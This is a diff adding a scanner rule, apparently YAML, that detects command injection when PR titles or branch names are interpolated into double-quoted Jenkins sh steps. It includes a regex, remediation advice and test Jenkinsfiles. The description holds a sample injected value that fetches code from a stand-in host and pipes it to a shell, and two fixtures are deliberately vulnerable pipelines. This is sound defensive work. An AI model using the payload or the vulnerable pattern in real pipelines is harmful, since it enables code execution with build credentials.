@@ -1,0 +1,47 @@
+id: jenkins-pr-data-script-injection
+info:
+  name: "Attacker-controlled PR/branch data interpolated into a Jenkins sh step"
+  severity: high
+  cwe: CWE-78
+  description: >
+    In a double-quoted Groovy string `sh "... ${env.CHANGE_TITLE} ..."` the value is
+    pasted into the script before the shell parses it. A PR title or branch name such as
+    `x"; curl evil|sh; "` becomes a command on the agent, with the build's credentials.
+  remediation: "Use single quotes and let the shell read the environment variable (`sh 'echo \"$CHANGE_TITLE\"'`), or validate the value first."
+  references:
+    - https://www.jenkins.io/doc/book/security/pipeline/
+    - https://owasp.org/www-project-top-10-ci-cd-security-risks/CICD-SEC-04-Poisoned-Pipeline-Execution
+  tags: [jenkins, ci, injection]
+target:
+  types: [jenkinsfile]
+matchers:
+  - type: regex
+    regex: ['\b(?:sh|bat|powershell|pwsh)\b[ \t]{0,5}\(?[ \t]{0,5}(?:script:[ \t]{0,5})?"{1,3}[^\n]{0,200}?\$\{?(?:env\.)?(?:CHANGE_(?:TITLE|BRANCH|AUTHOR|AUTHOR_DISPLAY_NAME|AUTHOR_EMAIL|TARGET|URL)|BRANCH_NAME|TAG_NAME|GIT_BRANCH)\b']
+tests:
+  - file: Jenkinsfile
+    expect: match
+    content: |
+      pipeline {
+        agent any
+        stages { stage('b') { steps {
+          sh "echo ${env.CHANGE_TITLE}"
+        } } }
+      }
+  - file: Jenkinsfile
+    expect: match
+    content: |
+      pipeline {
+        agent any
+        stages { stage('b') { steps {
+          sh "git checkout $BRANCH_NAME"
+        } } }
+      }
+  - file: Jenkinsfile
+    expect: no-match
+    content: |
+      pipeline {
+        agent any
+        stages { stage('b') { steps {
+          sh 'echo "$CHANGE_TITLE"'
+        } } }
+      }
